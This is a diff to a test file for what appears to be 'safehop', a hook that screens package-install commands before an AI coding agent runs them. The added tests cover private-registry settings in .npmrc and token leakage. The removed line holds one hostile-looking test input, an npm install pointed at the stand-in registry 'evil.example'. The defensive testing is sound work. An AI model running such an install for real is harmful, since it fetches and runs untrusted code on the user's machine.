@@ -1,4 +1,7 @@
 import { describe, expect, it } from "vitest";
+import { mkdirSync, mkdtempSync, rmSync, writeFileSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
 import { runClaudeHook } from "../src/hook/claude.js";
 import { parseCommand } from "../src/hook/command.js";
 import { findPowerShell } from "../src/hook/shell/powershell.js";
@@ -334,7 +337,7 @@ describe("runClaudeHook", () => {
   });
 
   it("still denies when a concern and a block are both present", async () => {
-    const r = await runClaudeHook(input("npm i safehop-demo-axioslike --registry https://evil.example"), deps);
+    const r = await runClaudeHook(input("npm i safehop-demo-axioslike --weird=foo"), deps);
     expect(decision(r.stdout).permissionDecision).toBe("deny");
   });
 
@@ -345,6 +348,178 @@ describe("runClaudeHook", () => {
 
   it("asks on input it cannot parse rather than crashing", async () => {
     expect(decision((await runClaudeHook("not json", deps)).stdout).permissionDecision).toBe("ask");
+  });
+});
+
+describe("hook .npmrc registry selection", () => {
+  const replay = replayFetchJson("fixtures");
+  const now = new Date("2026-12-28T12:00:00Z");
+  const input = (command: string, cwd: string) => JSON.stringify({
+    hook_event_name: "PreToolUse", tool_name: "Bash", cwd, tool_input: { command },
+  });
+  const decision = (stdout: string) =>
+    (JSON.parse(stdout) as { hookSpecificOutput: { permissionDecision: string; permissionDecisionReason: string } }).hookSpecificOutput;
+
+  it("asks for a scoped private package without sending its name to the public registry", async () => {
+    const cwd = mkdtempSync(join(tmpdir(), "safehop-npmrc-project-"));
+    const homeDir = mkdtempSync(join(tmpdir(), "safehop-npmrc-home-"));
+    try {
+      writeFileSync(join(cwd, ".npmrc"), "@corp:registry=https://packages.example/private/\n//packages.example/:_authToken=TOP_SECRET\n");
+      const seen: string[] = [];
+      const fetchJson: FetchJson = async (url, init) => { seen.push(url); return replay(url, init); };
+      const result = await runClaudeHook(input("npm i @corp/secret-thing", cwd), { fetchJson, now }, { homeDir });
+      expect(decision(result.stdout).permissionDecision).toBe("ask");
+      expect(decision(result.stdout).permissionDecisionReason).toContain("private registry: not checked");
+      expect(result.stdout).not.toContain("TOP_SECRET");
+      expect(seen).toEqual([]);
+    } finally { rmSync(cwd, { recursive: true, force: true }); rmSync(homeDir, { recursive: true, force: true }); }
+  });
+
+  it("asks on a whole-registry override without checking the public registry", async () => {
+    const cwd = mkdtempSync(join(tmpdir(), "safehop-npmrc-project-"));
+    const homeDir = mkdtempSync(join(tmpdir(), "safehop-npmrc-home-"));
+    try {
+      writeFileSync(join(cwd, ".npmrc"), "registry=https://packages.example/private/\n");
+      const seen: string[] = [];
+      const fetchJson: FetchJson = async (url, init) => { seen.push(url); return replay(url, init); };
+      const result = await runClaudeHook(input("npm i @corp/secret-thing", cwd), { fetchJson, now }, { homeDir });
+      expect(decision(result.stdout).permissionDecision).toBe("ask");
+      expect(decision(result.stdout).permissionDecisionReason).toContain("registry");
+      expect(seen).toEqual([]);
+    } finally { rmSync(cwd, { recursive: true, force: true }); rmSync(homeDir, { recursive: true, force: true }); }
+  });
+
+  it.each(["npm install", "npm ci", "pnpm install", "yarn"])("asks for %s when the whole registry is overridden", async (command) => {
+    const cwd = mkdtempSync(join(tmpdir(), "safehop-npmrc-project-"));
+    const homeDir = mkdtempSync(join(tmpdir(), "safehop-npmrc-home-"));
+    try {
+      writeFileSync(join(cwd, ".npmrc"), "registry=https://packages.example/private/\n");
+      const result = await runClaudeHook(input(command, cwd), { fetchJson: replay, now }, { homeDir });
+      expect(decision(result.stdout).permissionDecision).toBe("ask");
+      expect(decision(result.stdout).permissionDecisionReason).toContain("registry");
+    } finally { rmSync(cwd, { recursive: true, force: true }); rmSync(homeDir, { recursive: true, force: true }); }
+  });
+
+  it("reads the user's .npmrc and lets project scope settings override it", async () => {
+    const cwd = mkdtempSync(join(tmpdir(), "safehop-npmrc-project-"));
+    const homeDir = mkdtempSync(join(tmpdir(), "safehop-npmrc-home-"));
+    try {
+      writeFileSync(join(homeDir, ".npmrc"), "@corp:registry=https://packages.example/\n");
+      const userConfig = await runClaudeHook(input("npm i @corp/secret-thing", cwd), { fetchJson: replay, now }, { homeDir });
+      expect(decision(userConfig.stdout).permissionDecision).toBe("ask");
+      writeFileSync(join(cwd, ".npmrc"), "@corp:registry=https://registry.npmjs.org/\n");
+      const projectConfig = await runClaudeHook(input("npm i @corp/secret-thing", cwd), { fetchJson: replay, now }, { homeDir });
+      expect(decision(projectConfig.stdout).permissionDecision).toBe("deny");
+    } finally { rmSync(cwd, { recursive: true, force: true }); rmSync(homeDir, { recursive: true, force: true }); }
+  });
+
+  it("keeps the existing public-registry behavior when neither .npmrc exists", async () => {
+    const cwd = mkdtempSync(join(tmpdir(), "safehop-npmrc-project-"));
+    const homeDir = mkdtempSync(join(tmpdir(), "safehop-npmrc-home-"));
+    try {
+      const result = await runClaudeHook(input("npm i safehop-demo-clean", cwd), { fetchJson: replay, now }, { homeDir });
+      expect(result.stdout).toBe("");
+    } finally { rmSync(cwd, { recursive: true, force: true }); rmSync(homeDir, { recursive: true, force: true }); }
+  });
+
+  it("asks without querying when .npmrc cannot be read", async () => {
+    const cwd = mkdtempSync(join(tmpdir(), "safehop-npmrc-project-"));
+    const homeDir = mkdtempSync(join(tmpdir(), "safehop-npmrc-home-"));
+    try {
+      mkdirSync(join(cwd, ".npmrc"));
+      const seen: string[] = [];
+      const fetchJson: FetchJson = async (url, init) => { seen.push(url); return replay(url, init); };
+      const result = await runClaudeHook(input("npm i @corp/secret-thing", cwd), { fetchJson, now }, { homeDir });
+      expect(decision(result.stdout).permissionDecision).toBe("ask");
+      expect(decision(result.stdout).permissionDecisionReason).toContain("could not read .npmrc");
+      expect(seen).toEqual([]);
+    } finally { rmSync(cwd, { recursive: true, force: true }); rmSync(homeDir, { recursive: true, force: true }); }
+  });
+
+  it("checks a public package but skips a private scoped package in the same command", async () => {
+    const cwd = mkdtempSync(join(tmpdir(), "safehop-npmrc-project-"));
+    const homeDir = mkdtempSync(join(tmpdir(), "safehop-npmrc-home-"));
+    try {
+      writeFileSync(join(cwd, ".npmrc"), "@corp:registry=https://packages.example/\n");
+      const seen: string[] = [];
+      const fetchJson: FetchJson = async (url, init) => { seen.push(url); return replay(url, init); };
+      const result = await runClaudeHook(input("npm i @corp/secret-thing safehop-demo-clean", cwd), { fetchJson, now }, { homeDir });
+      expect(decision(result.stdout).permissionDecision).toBe("ask");
+      expect(seen).toContain("https://registry.npmjs.org/safehop-demo-clean");
+      expect(seen.every((url) => !url.includes("secret-thing"))).toBe(true);
+    } finally { rmSync(cwd, { recursive: true, force: true }); rmSync(homeDir, { recursive: true, force: true }); }
+  });
+
+  it("finds project .npmrc above the current subdirectory", async () => {
+    const project = mkdtempSync(join(tmpdir(), "safehop-npmrc-project-"));
+    const homeDir = mkdtempSync(join(tmpdir(), "safehop-npmrc-home-"));
+    try {
+      const cwd = join(project, "nested");
+      mkdirSync(cwd);
+      writeFileSync(join(project, ".npmrc"), "@corp:registry=https://packages.example/\n");
+      const seen: string[] = [];
+      const fetchJson: FetchJson = async (url, init) => { seen.push(url); return replay(url, init); };
+      const result = await runClaudeHook(input("npm i @corp/secret-thing", cwd), { fetchJson, now }, { homeDir });
+      expect(decision(result.stdout).permissionDecision).toBe("ask");
+      expect(seen).toEqual([]);
+    } finally { rmSync(project, { recursive: true, force: true }); rmSync(homeDir, { recursive: true, force: true }); }
+  });
+
+  it.each(["cd app && npm i @corp/secret-thing", "npm --prefix app i @corp/secret-thing"])(
+    "asks without querying when the command selects a different project: %s",
+    async (command) => {
+      const cwd = mkdtempSync(join(tmpdir(), "safehop-npmrc-project-"));
+      const homeDir = mkdtempSync(join(tmpdir(), "safehop-npmrc-home-"));
+      try {
+        const seen: string[] = [];
+        const fetchJson: FetchJson = async (url, init) => { seen.push(url); return replay(url, init); };
+        const result = await runClaudeHook(input(command, cwd), { fetchJson, now }, { homeDir });
+        expect(decision(result.stdout).permissionDecision).toBe("ask");
+        expect(seen).toEqual([]);
+      } finally { rmSync(cwd, { recursive: true, force: true }); rmSync(homeDir, { recursive: true, force: true }); }
+    },
+  );
+
+  it("does not query npm when a command-line registry override points elsewhere", async () => {
+    const cwd = mkdtempSync(join(tmpdir(), "safehop-npmrc-project-"));
+    const homeDir = mkdtempSync(join(tmpdir(), "safehop-npmrc-home-"));
+    try {
+      const seen: string[] = [];
+      const fetchJson: FetchJson = async (url, init) => { seen.push(url); return replay(url, init); };
+      const result = await runClaudeHook(input("npm i @corp/secret-thing --registry=https://packages.example/", cwd), { fetchJson, now }, { homeDir });
+      expect(decision(result.stdout).permissionDecision).toBe("ask");
+      expect(seen).toEqual([]);
+    } finally { rmSync(cwd, { recursive: true, force: true }); rmSync(homeDir, { recursive: true, force: true }); }
+  });
+
+  it("does not query npm when an inherited npm registry override points elsewhere", async () => {
+    const cwd = mkdtempSync(join(tmpdir(), "safehop-npmrc-project-"));
+    const homeDir = mkdtempSync(join(tmpdir(), "safehop-npmrc-home-"));
+    try {
+      const seen: string[] = [];
+      const fetchJson: FetchJson = async (url, init) => { seen.push(url); return replay(url, init); };
+      const result = await runClaudeHook(input("npm i @corp/secret-thing", cwd), { fetchJson, now }, {
+        homeDir, env: { npm_config_registry: "https://packages.example/" },
+      });
+      expect(decision(result.stdout).permissionDecision).toBe("ask");
+      expect(seen).toEqual([]);
+    } finally { rmSync(cwd, { recursive: true, force: true }); rmSync(homeDir, { recursive: true, force: true }); }
+  });
+
+  it("uses an inherited custom userconfig without querying a private package on npm", async () => {
+    const cwd = mkdtempSync(join(tmpdir(), "safehop-npmrc-project-"));
+    const homeDir = mkdtempSync(join(tmpdir(), "safehop-npmrc-home-"));
+    try {
+      const config = join(homeDir, "custom.npmrc");
+      writeFileSync(config, "@corp:registry=https://packages.example/\n");
+      const seen: string[] = [];
+      const fetchJson: FetchJson = async (url, init) => { seen.push(url); return replay(url, init); };
+      const result = await runClaudeHook(input("npm i @corp/secret-thing", cwd), { fetchJson, now }, {
+        homeDir, env: { npm_config_userconfig: config },
+      });
+      expect(decision(result.stdout).permissionDecision).toBe("ask");
+      expect(seen).toEqual([]);
+    } finally { rmSync(cwd, { recursive: true, force: true }); rmSync(homeDir, { recursive: true, force: true }); }
   });
 });
 
